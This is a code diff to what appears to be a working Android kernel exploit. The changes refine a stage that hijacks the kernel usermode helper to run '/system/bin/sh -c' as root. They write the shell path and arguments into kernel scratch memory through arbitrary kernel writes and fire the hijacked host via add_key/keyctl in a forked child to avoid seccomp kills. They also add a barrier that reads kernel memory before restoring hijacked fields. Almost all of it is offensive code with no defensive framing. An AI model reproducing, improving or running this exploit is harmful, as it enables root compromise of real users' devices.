@@ -13,6 +13,7 @@
 
 #include <cstdio>
 #include <cstring>
+#include <sys/wait.h>
 #include <thread>
 
 #include "attack/ops.hpp"
@@ -832,6 +833,12 @@ namespace ghostlock::session::backend {
             }
             constexpr uint64_t kArgvOff = 0x200;
             constexpr uint64_t kCompOff = 0x300;
+            /* Strings live in persistent .bss scratch (disjoint from W1's
+             * +0x100..+0x117 window, argv at +0x200 and comp at +0x300) so UMH
+             * never points into transient task->comm buffers (issue #95). */
+            constexpr uint64_t kStrPathOff = 0x400;
+            constexpr uint64_t kStrArg1Off = 0x410;
+            constexpr uint64_t kStrDotOff = 0x420;
             const uintptr_t kimage = kernel::KIMAGE_TEXT_BASE;
             const auto data_alias = [&](uint64_t image_offset) -> uintptr_t {
                 return session.addresses.data_alias(
@@ -1075,28 +1082,36 @@ namespace ghostlock::session::backend {
                 arg1 = path;
                 arg2 = path;
             } else {
-                path = comm_a.task.load() + comm_off;
+                path = data_alias(*scratch + kStrPathOff);
                 arg0 = path;
-                arg1 = comm_b.task.load() + comm_off;
-                arg2 = comm_c.task.load() + comm_off;
+                arg1 = data_alias(*scratch + kStrArg1Off);
+                arg2 = data_alias(*scratch + kStrDotOff);
             }
 
             /* Host choice: binder's trigger is a plain open/close (no seccomp
              * risk); key_gc is the clean-tail host but its syscalls may be
              * filtered and a SIGSYS would kill the run. The plan's diagnostic
              * can promote key_gc once the filter is known. */
+            /* Only hosts with both a trigger and a restorable profile entry:
+             * prefer key_gc (quiet non-binder work item, restorable on 6.6
+             * where binder's neighbours are not) over binder. */
             const profile::UmhHostFacts *host = nullptr;
             const char *host_name = "";
-            if (umh.binder.symbol.has_value() && umh.binder.symbol.value() != 0) {
-                host = &umh.binder;
-                host_name = "binder";
-            } else if (umh.key_gc.symbol.has_value() &&
-                       umh.key_gc.symbol.value() != 0) {
+            const bool key_gc_ok = umh.key_gc.symbol.has_value() &&
+                                   umh.key_gc.symbol.value() != 0 &&
+                                   umh.key_gc.restorable.value_or(0) == 1;
+            const bool binder_ok = umh.binder.symbol.has_value() &&
+                                   umh.binder.symbol.value() != 0 &&
+                                   umh.binder.restorable.value_or(0) == 1;
+            if (key_gc_ok) {
                 host = &umh.key_gc;
                 host_name = "key_gc";
+            } else if (binder_ok) {
+                host = &umh.binder;
+                host_name = "binder";
             }
             if (host == nullptr) {
-                pr_warning("umh stage: no usable host in the profile\n");
+                pr_warning("umh stage: no restorable trigger host in profile; refusing UMH before carrier work\n");
                 stop_threads();
                 return StageResult::Failed;
             }
@@ -1843,9 +1858,48 @@ namespace ghostlock::session::backend {
                         all_ok = false;
                 return all_ok;
             };
+            /* Bounds check: string region +0x400..+0x440 must stay inside the
+             * anchor window and clear of W1's +0x100 window. */
+            if (!lab_insert_only) {
+                const auto &lay = profile.select_stack_layout();
+                bool span_ok = false;
+                if (lay.lock_anchor_image.has_value() && lay.lock_anchor_bytes.has_value()) {
+                    const uint64_t a_img = *lay.lock_anchor_image;
+                    const uint64_t a_bytes = *lay.lock_anchor_bytes;
+                    if (*scratch >= a_img) {
+                        const uint64_t span_end = (*scratch - a_img) + kStrDotOff + 0x20;
+                        span_ok = span_end <= a_bytes;
+                    }
+                }
+                if (!span_ok) {
+                    pr_warning("umh stage: scratch string span 0x400..0x440 outside safe anchor window\n");
+                    (void) restore_list();
+                    clear_carrier_release();
+                    stop_threads();
+                    master.reset();
+                    return StageResult::Failed;
+                }
+            }
+            const auto cw_str = [&](uintptr_t dst, const std::string &text, const char *desc) {
+                std::string b = text;
+                b.push_back('\0');
+                while (b.size() % 8 != 0) b.push_back('\0');
+                for (size_t i = 0; i < b.size(); i += 8) {
+                    uint64_t w = 0;
+                    std::memcpy(&w, b.data() + i, 8);
+                    if (!cw(dst + i, w, desc)) return false;
+                }
+                return true;
+            };
+            if (!lab_insert_only) {
+                ok = ok && cw_str(data_alias(*scratch + kStrPathOff), "/system/bin/sh", "umh str path");
+                ok = ok && cw_str(data_alias(*scratch + kStrArg1Off), "-c", "umh str arg1");
+                ok = ok && cw_str(data_alias(*scratch + kStrDotOff), dot, "umh str dot");
+            }
             ok = ok && cw(data_alias(*scratch + kArgvOff), arg0, "umh argv0");
             ok = ok && cw(data_alias(*scratch + kArgvOff + 8), arg1, "umh argv1");
             ok = ok && cw(data_alias(*scratch + kArgvOff + 16), arg2, "umh argv2");
+            ok = ok && cw(data_alias(*scratch + kArgvOff + 24), 0, "umh argv3 null");
             const uintptr_t list =
                     data_alias(*scratch + kCompOff + required(umh.comp_task_list));
             ok = ok && cw(data_alias(*scratch + kCompOff + required(umh.comp_task_list)),
@@ -1889,20 +1943,42 @@ namespace ghostlock::session::backend {
                 } else {
                     pr_warning("umh stage: no binder device errno=%d\n", errno);
                 }
+            } else if (strcmp(host_name, "key_gc") == 0) {
+                /* Run add_key/keyctl in a forked child so an app-seccomp
+                 * SIGSYS kills only that child, never the exploit process. */
+                const pid_t tp = fork();
+                if (tp == 0) {
+                    const long key = syscall(SYS_add_key, "user", "ghostlock",
+                                             "x", 1, -2);
+                    if (key < 0) _exit(2);
+                    (void) syscall(SYS_keyctl, 3 /* KEYCTL_REVOKE */, key, 0, 0, 0);
+                    _exit(0);
+                }
+                if (tp > 0) {
+                    int st = 0;
+                    (void) waitpid(tp, &st, 0);
+                    pr_info("umh stage: key_gc trigger child status=0x%x\n", st);
+                    triggered = WIFEXITED(st) && WEXITSTATUS(st) == 0;
+                }
             }
-            bool marker_seen = false;
+            /* Kernel-touch barrier: umh_complete's xchg(&complete, NULL) is the
+             * last store to sub_info before the kernel thread returns into
+             * userspace. Watching it become 0 via carrier_read (independent of
+             * any marker file or script write permission) means restore below
+             * cannot race the kernel thread on borrowed fields. */
+            bool kernel_done = false;
             if (triggered) {
-                for (int32_t i = 0; i < 300; i++) {
-                    if (access(marker.c_str(), F_OK) == 0) {
-                        marker_seen = true;
+                for (int32_t i = 0; i < 400; i++) {
+                    uintptr_t cur = 1;
+                    if (carrier_read(fdc, fdd, host_target(required(umh.sub_complete)), &cur) &&
+                        cur == 0) {
+                        kernel_done = true;
                         break;
                     }
-                    if ((i % 50) == 0) {
-                        pr_info("[T+%.0fms] umh stage: waiting for the helper marker\n",
-                                attack::timer_ms());
-                    }
-                    usleep(100000);
+                    usleep(10000);
                 }
+                if (kernel_done) usleep(1000);
+                __sync_synchronize();
             }
 
             const bool host_restored = restore_host();
@@ -1916,12 +1992,12 @@ namespace ghostlock::session::backend {
                 attack::timer_mark("handoff incomplete");
                 return StageResult::Failed;
             }
-            if (!marker_seen) {
+            if (!kernel_done) {
                 master.reset();
-                pr_warning("umh stage: no helper marker; host restored best-effort\n");
+                pr_warning("umh stage: completion barrier timed out; host restored verified\n");
                 return StageResult::Failed;
             }
-            pr_info("umh stage: helper ran as root; marker=%s\n", marker.c_str());
+            pr_info("umh stage: kernel umh thread finished sub_info writes; host restored\n");
             attack::timer_mark("umh helper ran");
             /* The helper is running the real root script; wait for its handoff
              * summary and enforcing restore exactly as the victim frontend
@@ -2255,18 +2331,23 @@ namespace ghostlock::session::backend {
 
             const profile::UmhHostFacts *host = nullptr;
             const char *host_name = "";
-            if (umh.binder.symbol.has_value() && umh.binder.symbol.value() != 0) {
-                host = &umh.binder;
-                host_name = "binder";
-            } else if (umh.key_gc.symbol.has_value() &&
-                       umh.key_gc.symbol.value() != 0) {
+            const bool key_gc_ok = umh.key_gc.symbol.has_value() &&
+                                   umh.key_gc.symbol.value() != 0 &&
+                                   umh.key_gc.restorable.value_or(0) == 1;
+            const bool binder_ok = umh.binder.symbol.has_value() &&
+                                   umh.binder.symbol.value() != 0 &&
+                                   umh.binder.restorable.value_or(0) == 1;
+            if (key_gc_ok) {
                 host = &umh.key_gc;
                 host_name = "key_gc";
+            } else if (binder_ok) {
+                host = &umh.binder;
+                host_name = "binder";
             }
             if (host == nullptr) {
-                pr_warning("umh pipe: no usable host in the profile\n");
+                pr_warning("umh pipe: no restorable host in profile; legacy carrier\n");
                 stop_threads();
-                return StageResult::Failed;
+                return std::nullopt;
             }
             umh_core_facts core{};
             if (!umh_core_fill(umh, *host, &core)) {
@@ -2393,6 +2474,7 @@ namespace ghostlock::session::backend {
                 }
                 stop_threads();
                 master.reset();
+                if (qrc == -2) return std::nullopt; /* host untouched; try misc carrier */
                 return StageResult::Failed;
             }
             bool triggered = false;
